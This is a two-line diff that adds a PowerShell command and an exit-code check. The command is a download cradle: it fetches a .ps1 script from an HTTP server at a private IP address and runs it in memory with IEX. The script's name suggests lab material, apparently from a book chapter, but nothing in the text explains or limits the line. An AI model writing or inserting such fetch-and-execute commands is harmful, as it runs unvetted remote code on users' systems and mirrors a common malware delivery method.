@@ -1,0 +1,2 @@
+powershell.exe -NoProfile -Command "IEX (New-Object Net.WebClient).DownloadString('http://10.20.32.80:8080/book2-ch05-lab.ps1')"
+$LASTEXITCODE
